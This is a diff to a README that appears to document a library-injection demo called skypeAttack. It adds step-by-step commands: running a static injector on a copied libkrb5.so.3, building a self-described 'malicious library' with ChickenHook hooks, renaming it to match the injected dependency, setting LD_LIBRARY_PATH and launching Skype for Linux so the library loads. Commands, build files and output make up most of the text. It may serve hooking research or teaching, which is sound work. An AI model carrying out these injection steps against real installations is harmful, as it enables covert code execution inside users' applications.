@@ -90,8 +90,118 @@ cd skypeAttack
 ```
  cp /usr/lib/x86_64-linux-gnu/libkrb5.so.3 .
 ```
+
 #### 3. Run static injector:
 
 ```
+../staticInjector libkrb5.so.3 libkrb5support.so.0 /usr/lib/x86_64-linux-gnu/libkrb5support.so.0
+```
 
+Output:
+```
+[...]
+Adding: <krb5int_free_plugin_dir_data> type<b> st_value<3c00> st_info<12> st_other<7f083cf4a080>
+Adding: <k5_json_string_unbase64> type<b> st_value<65d0> st_info<12> st_other<0>
+Symbol hooks generation finished
+```
+This generated a file named:
+```
+libkrb5support.so.0.cpp
+```
+This file contains the symbols we have to export within our malicious library.
+
+#### 4. Add symbols to your library
+
+In CMakeLists.txt in linuxTest/skypeAttack you have to add the "libkrb5support.so.0.cpp" entry to add_library:
+
+```
+add_library (skypeAttack SHARED
+        hook.cpp
+        libkrb5support.so.0.cpp
+        )
+```
+
+Also don't forget to rename the library from exampleAttack to skypeAttack
+
+You're CMakeLists.txt should look like this:
+
+```
+cmake_minimum_required(VERSION 3.4.1)
+
+add_library (skypeAttack SHARED
+        hook.cpp
+        libkrb5support.so.0.cpp
+        )
+
+target_include_directories(skypeAttack PUBLIC
+        ${CMAKE_SOURCE_DIR}/artifacts/ChickenHook/${CMAKE_LIBRARY_ARCHITECTURE}/include/
+        )
+target_link_libraries(skypeAttack
+        # add chickenhook here
+        ${CMAKE_SOURCE_DIR}/artifacts/ChickenHook/${CMAKE_LIBRARY_ARCHITECTURE}/lib/libChickenHook.a
+        dl
+        pthread
+        )
+
+set_property(TARGET skypeAttack PROPERTY CXX_STANDARD 11)
+set_property(TARGET skypeAttack PROPERTY POSITION_INDEPENDENT_CODE ON)
+```
+
+#### 5. build your library
+
+change back to build/linuxTest/skypeAttack
+and run again make
+
+```
+make
+```
+
+output:
+```
+[...]
+[100%] Built target skypeAttack
+```
+
+#### 6. Change libskypeAttack.so name
+
+Now we have to rename our malicious library to the name staticInjector generated for us. Let's have a look into libkrb5.so's dependency table:
+```
+ldd libkrb5.so.3
+```
+
+output:
+```
+        linux-vdso.so.1 (0x00007ffc0d9e4000)
+        libk5crypto.so.3 => /usr/lib/x86_64-linux-gnu/libk5crypto.so.3 (0x00007f8916a6d000)
+        libcom_err.so.2 => /lib/x86_64-linux-gnu/libcom_err.so.2 (0x00007f8916869000)
+        libaaaaaaaaaaaaa.so => not found
+        libkeyutils.so.1 => /lib/x86_64-linux-gnu/libkeyutils.so.1 (0x00007f8916665000)
+        libresolv.so.2 => /lib/x86_64-linux-gnu/libresolv.so.2 (0x00007f891644a000)
+        libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007f8916059000)
+        libkrb5support.so.0 => /usr/lib/x86_64-linux-gnu/libkrb5support.so.0 (0x00007f8915e4e000)
+        libpthread.so.0 => /lib/x86_64-linux-gnu/libpthread.so.0 (0x00007f8915c2f000)
+        /lib64/ld-linux-x86-64.so.2 (0x00007f8916f75000)
+        libdl.so.2 => /lib/x86_64-linux-gnu/libdl.so.2 (0x00007f8915a2b000)
+
+```
+
+staticInjector generated the name "libaaaaaaaaaaaaa.so", so let's rename our library:
+
+```
+cp libskypeAttack.so libaaaaaaaaaaaaa.so
+```
+
+Now add your folder to LD_LIBRARY_PATH:
+
+```
+ export LD_LIBRARY_PATH=$LD_LIBRARY_PATH:$(pwd)
+```
+
+> Instead you can copy libaaaaaaaaaaaaa.so into /usr/lib/x86_64-linux-gnu/ but be careful! This can break your OS!
+
+7. Start skype
+Now run
+
+```
+/usr/share/skypeforlinux/skypeforlinux
 ```
